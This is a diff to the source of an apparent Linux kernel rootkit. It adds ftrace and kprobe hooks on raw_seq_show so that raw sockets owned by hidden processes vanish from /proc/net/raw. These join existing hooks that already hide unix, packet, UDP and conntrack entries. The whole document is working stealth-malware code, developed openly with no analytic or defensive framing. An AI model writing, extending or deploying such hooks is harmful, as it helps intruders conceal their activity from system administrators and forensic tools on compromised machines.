@@ -916,6 +916,7 @@ static notrace asmlinkage long hooked_inet_bind32(const struct pt_regs *regs)
  * hide when the bound path or the peer path matches a hidden pattern. */
 static asmlinkage long (*orig_unix_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_packet_seq_show)(struct seq_file *seq, void *v);
+static asmlinkage long (*orig_raw_seq_show)(struct seq_file *seq, void *v);
 
 /* One bound address, either namespace:
  * - pathname: sun_path[0] != '\0', match the full path and the .cache_
@@ -1048,6 +1049,20 @@ static notrace asmlinkage long hooked_packet_seq_show(struct seq_file *seq,
         return 0;
     return orig_packet_seq_show(seq, v);
 }
+/* KP-P2: /proc/net/raw (raw_seq_show, v4+v6 share one callback) — a
+ * hidden process with a SOCK_RAW socket (ping, custom ICMP) would leak
+ * there. Same inode test as packet, same skip-the-row contract. */
+static notrace asmlinkage long hooked_raw_seq_show(struct seq_file *seq,
+                                                   void *v)
+{
+    struct sock *sk = v;
+
+    if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE)
+        return orig_raw_seq_show(seq, v);
+    if (packet_sock_hidden(sk))
+        return 0;
+    return orig_raw_seq_show(seq, v);
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -1063,6 +1078,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
     /* KP-P1: AF_PACKET rows of hidden sockets vanish from /proc/net/packet. */
     HOOK("packet_seq_show", hooked_packet_seq_show, &orig_packet_seq_show),
+    /* KP-P2: SOCK_RAW rows vanish from /proc/net/raw (one cb for v4+v6). */
+    HOOK("raw_seq_show", hooked_raw_seq_show, &orig_raw_seq_show),
 };
 #else
 /* v8.8 (N1): <4.17 kprobe NCH_KPRE backend.
@@ -1222,6 +1239,16 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
 /* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in dx. Skip the
  * original for a hidden-socket inode so the row is never rendered. */
 static int hook_packet_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->dx;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
+static int hook_raw_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->dx;
     struct sock *sk = v;
@@ -1408,6 +1435,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
+    HOOK("raw_seq_show", hook_raw_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
     KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
